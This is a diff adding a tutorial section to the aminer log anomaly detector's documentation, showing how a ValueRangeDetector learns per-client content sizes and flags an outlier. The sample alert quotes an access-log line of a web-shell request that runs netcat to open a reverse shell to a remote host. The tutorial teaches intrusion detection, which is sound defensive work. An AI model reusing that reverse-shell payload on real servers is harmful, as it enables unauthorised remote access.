@@ -373,6 +373,74 @@ The value and combination detectors are relatively static, i.e., they do not con
 
 In more detail, the event correlation detector creates random hypotheses between pairs of value occurrences that are observed once, and then continues to test these hypotheses until eventually discarding the ones that appear unstable, i.e., have not been observed a sufficient amount of times, and transforming the ones that are stable into rules, i.e., correlations that are reported as anomalies when violated. Note that correlations are not always necessarily strict, but instead based on statistical binomial tests. This means that rules that were observed to occur with a certain probability, will be tested against that percentage, i.e., a certain number of failed tests may be allowed without reporting an anomaly. 
 
+### Try it out: Run aminer with value range detector
+
+Use the training file and train the aminer with the following analysis component:
+
+```yaml
+  - type: 'ParserCount'
+    paths:
+      - '/parser/model/status_code' # Apache Access 
+    report_interval: 10
+
+  - type: 'ValueRangeDetector'
+    paths:
+      - '/parser/model/content_size'
+    id_path_list:
+      - '/parser/model/client_ip/client_ip'
+    learn_mode: True
+```
+
+As we specify the client IP in the id_path_list parameter, the aminer will learn the minimum and maximum values of the content size (specified in the paths parameter) separately for each client IP. Check out the persistency to see what this means:
+
+```
+sudo cat /var/lib/aminer/ValueRangeDetector/Default
+[{"tuple:('3232238270',)": 163, "tuple:('3232238084',)": 0, "tuple:()": 110, "tuple:('3232238318',)": 163, "tuple:('3232238280',)": 163}, {"tuple:('3232238270',)": 50928, "tuple:('3232238084',)": 50928, "tuple:()": 110, "tuple:('3232238318',)": 50928, "tuple:('3232238280',)": 50927}]
+```
+
+Note that IP addresses are represented in decimal format. For example, the address 3232238318 occurred with a minimum content size of 163 and a maximum size of 50928. Now switch from the training file to the detection file and run the aminer again with learn_mode set to False.
+
+```
+{
+  "AnalysisComponent": {
+    "AnalysisComponentIdentifier": 3,
+    "AnalysisComponentType": "ValueRangeDetector",
+    "AnalysisComponentName": "ValueRangeDetector3",
+    "Message": "Value range anomaly detected",
+    "PersistenceFileName": "Default",
+    "TrainingMode": false,
+    "AffectedLogAtomPaths": [
+      "/parser/model/content_size"
+    ],
+    "AffectedLogAtomValues": [
+      131
+    ],
+    "Range": [
+      163,
+      50928
+    ],
+    "IDpaths": [
+      "/parser/model/client_ip/client_ip"
+    ],
+    "IDvalues": [
+      "3232238318"
+    ]
+  },
+  "LogData": {
+    "RawLogData": [
+      "192.168.10.238 - - [04/Mar/2020:19:32:50 +0000] \"GET /static/evil.php?cmd=netcat%20-e%20/bin/bash%20192.168.10.238%209951 HTTP/1.1\" 200 131 \"-\" \"curl/7.58.0\""
+    ],
+    "Timestamps": [
+      1583350370
+    ],
+    "DetectionTimestamp": 1653044208.14,
+    "LogLinesCount": 1
+  }
+}
+```
+
+As you see, there is an anomaly for an event related to command injection, in particular, the content size 131 retrieved by the command is smaller than the minimum observed content of 163. Note, for example, address 3232238084 has a minimum value of 0, so it is essential to split up the learned sizes by the IP addresses, otherwise the attack would not have triggered the alert since 131 > 0.
+
 ### Try it out: Run aminer with event correlation detector
 Use the training file ``access_00`` for input and append the event correlation detector to the configuration of the aminer as follows:
 ```yaml
